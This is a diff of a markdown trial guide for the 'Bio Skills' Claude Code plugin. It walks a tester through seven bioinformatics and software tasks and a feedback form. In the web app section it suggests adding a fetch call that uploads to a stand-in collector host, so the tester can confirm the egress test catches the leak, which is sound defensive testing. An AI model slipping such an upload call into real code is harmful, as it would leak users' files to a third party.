@@ -1,11 +1,11 @@
 # Try Bio Skills on one real task (about 45 minutes)
 
-Every test so far was simulated: an agent played the user. This page is for a person to try one kind of work with a real question tool and report what happened.
+Every test so far was simulated: an agent played the user. This page is for a person to try one kind of work and report what happened.
 
 ## Before you start
 
-1. Install: `claude plugin install bio-skills --marketplace antunderwood/bio-skills` (skills are then namespaced, for example `/bio-skills:bio-grill`), or clone the repo and symlink `skills/*` into `~/.claude/skills/` for the short names.
-2. Use a scratch git repo with no remote. Do not use data you cannot share.
+1. Install as described in the README. Plugin commands carry a prefix (for example `/bio-skills:bio-grill`); a manual install gives the short names used below.
+2. Use a scratch folder under version control (git) with no remote. Do not use data you cannot share.
 3. Note the time you start, and keep a tally of every question the agent asks you.
 4. Tools used below: `git`, `uv`, `curl`, and per kind `docker`, `nextflow`, `cargo`, `gh`, `node` and `npm`. R is not needed (the examples use Python).
 
@@ -19,7 +19,7 @@ printf 'dl/\n.venv/\n' > .gitignore
 claude                   # start Claude Code in this folder
 ```
 
-In Claude Code, start as the example says: run `/bio-setup` first for the Package, Rust tool, Pipeline, Maintenance and Web app examples (it records the project type, data policy and reviewer, and `/bio-grill` stops without it unless you take the light path), and go straight to `/bio-grill` for the Analysis and Reproduction examples, where the light path is offered. Paste the request given under each example after `/bio-grill`. Accept the light path if it is offered and you think it fits. Where a step says "run", you can also ask the agent to run it.
+In Claude Code, start as the example says: run `/bio-setup` first for the Package, Rust tool, Pipeline, Maintenance and Web app examples (it records the project type, data policy and reviewer; `/bio-grill` asks for it first unless you take the light path), and go straight to `/bio-grill` for the Analysis and Reproduction examples, where the light path is offered. Paste the request given under each example after `/bio-grill`. Accept the light path if it is offered and you think it fits. Where a step says "run", you can also ask the agent to run it.
 
 ## 1. Analysis then figure: pasilla knock-down
 
@@ -54,7 +54,7 @@ Notes: the airway counts are in an S4 `.RData` object that `pyreadr` cannot read
 
 Start at `/bio-grill`. Request to paste: "Reproduce the main differential expression result of Himes et al. 2014 (PLoS ONE, PMID 24926665, PMC4057123): the dexamethasone-responsive genes in airway smooth muscle cells, GEO GSE52778. Start from processed gene counts, not reads."
 
-Then `/bio-explore` (it enters reproduction mode and asks you to fix the tolerance before running).
+Then `/bio-explore` (it enters reproduction mode and asks you to fix the acceptable difference before running).
 
 ## 3. Pipeline: Nextflow on the nf-core sarscov2 test data
 
@@ -72,7 +72,7 @@ docker info > /dev/null && echo "docker ok"
 nextflow -version | head -3
 ```
 
-Run `/bio-setup` first, then `/bio-grill`. Request to paste: "Build a small Nextflow pipeline that takes a sample sheet of paired-end FASTQ files, aligns them to the SARS-CoV-2 reference, and reports per-sample mapped read counts." Record the data SHA above in the scoping note.
+Run `/bio-setup` first, then `/bio-grill`. Request to paste: "Build a small Nextflow pipeline that takes a sample sheet of paired-end FASTQ files, aligns them to the SARS-CoV-2 reference, and reports per-sample mapped read counts." Record the commit ID (SHA) above in the scoping note.
 
 Then the full route: `/bio-spec`, `/bio-tickets`, `/bio-implement` for ticket 1. Expect `nextflow run . -profile test,docker --outdir results_test` to take seconds once images are cached, and a cold image pull to take longer. On an arm64 Mac the images run emulated.
 
@@ -99,7 +99,7 @@ EOF
 cd ..
 ```
 
-This slice-fetch script was adapted from what the test agents did and has not been run exactly as written; fix it if the remote fetch fails. Check the GIAB site yourself for the licence terms (they were not confirmed).
+This script has not been run exactly as written; fix it if the remote fetch fails. Check the GIAB site yourself for the licence terms (they were not confirmed).
 
 Run `/bio-setup` first, then `/bio-grill`. Request to paste: "Build a small Python package with a CLI that compares a query VCF against the GIAB HG002 truth set within the confident regions and reports precision and recall for SNVs and indels. Use only the chr20 slice in dl/." The skills will ask you for a query VCF: have the agent build one from the truth slice with known deliberate changes, so the expected precision and recall are exact.
 
@@ -125,7 +125,7 @@ Use files from a pinned tag (1.21 above), choose only well-formed BAMs (some sam
 
 Run `/bio-setup` first, then `/bio-grill`. Request to paste: "Port samtools flagstat to a small Rust CLI that gives identical output on well-formed BAM files."
 
-Then `/bio-spec`, `/bio-tickets` (for a port, ticket 1 is the characterisation harness that runs the pinned reference), and `/bio-implement`.
+Then `/bio-spec`, `/bio-tickets` (for a port, ticket 1 is a harness that runs the pinned reference tool and records its output), and `/bio-implement`.
 
 ## 6. Maintenance: a real bug in a small repo
 
@@ -139,7 +139,7 @@ Issues get closed and claims go stale: one issue used in testing was already clo
 
 Run `/bio-setup` first (or take the light path if the fix is small), then `/bio-grill`. Request to paste: "pyfaidx issue <number>: <one-line symptom>. Fix it without changing any other behaviour." Use the issue you picked.
 
-Then `/bio-spec` (or `/bio-tickets` directly for a small fix), whose first ticket should be the characterisation harness, then `/bio-implement`.
+Then `/bio-spec` (or `/bio-tickets` directly for a small fix), whose first ticket should record the current output, then `/bio-implement`.
 
 ## 7. Web app: a BED interval summary that never uploads your file
 
@@ -154,19 +154,19 @@ npm install
 npx playwright install chromium                   # about 100 MB, needs network once
 ```
 
-If `npm create vite` asks about a non-empty folder, choose to ignore the existing files. Run `/bio-setup` first (project type `webapp`), then `/bio-grill`. Request to paste: "Build a static, client-side web app where I drop a BED file and it shows the number of intervals, the total bases covered and the intervals drawn on a 1,000 base toy contig. The file must never leave the browser. Use dl/example.bed as the first fixture; the genome build is the toy build in its first line."
+If `npm create vite` asks about a non-empty folder, choose to ignore the existing files. Run `/bio-setup` first (project type `webapp`), then `/bio-grill`. Request to paste: "Build a static, client-side web app where I drop a BED file and it shows the number of intervals, the total bases covered and the intervals drawn on a 1,000 base toy contig. The file must never leave the browser. Use dl/example.bed as the first test file; the genome build is the toy build in its first line."
 
-Then `/bio-spec`, `/bio-tickets` (ticket 1 is the tracer: scaffold, load the fixture, show one number) and `/bio-implement` for ticket 1. When ticket 1 is done, check it yourself:
+Then `/bio-spec`, `/bio-tickets` (ticket 1 is the thin end-to-end first version: scaffold, load the test file, show one number) and `/bio-implement` for ticket 1. When ticket 1 is done, check it yourself:
 
 ```bash
-npm ci                 # CI uses the lock file, never npm install
+npm ci                 # automatic checks (CI) use the pinned versions file, never npm install
 npm test               # Vitest
 npm run build          # tsc && vite build, output in dist/
-npm run e2e            # the Playwright egress test against the built app
+npm run e2e            # Playwright test that no data leaves the browser, run against the built app
 cat .nvmrc             # the Node version the Pages workflow will use
 ```
 
-Expect the egress test to finish in seconds and to go red if you add a deliberate third-party request (for example a `fetch("https://collector.example.invalid/upload", ...)` in the file handler) and rebuild. If it stays green with that line in, tell the maintainer: that is the most important failure this workflow can have. Do not push to GitHub Pages as part of the trial.
+Expect that test to finish in seconds and to go red if you add a deliberate third-party request (for example a `fetch("https://collector.example.invalid/upload", ...)` in the file handler) and rebuild. If it stays green with that line in, tell the maintainer: that is the most important failure this workflow can have. Do not push to GitHub Pages as part of the trial.
 
 ## While you work, write down
 
@@ -186,4 +186,4 @@ Answer these in a few lines each:
 5. What was overhead you would cut?
 6. Would you use it again for this kind of task? Why or why not?
 
-Send the answers to the maintainer, with the scoping note, lab log or ADRs the run produced if you are happy to share them.
+Send the answers to the maintainer, with the scoping note, lab log or decision records the run produced if you are happy to share them.
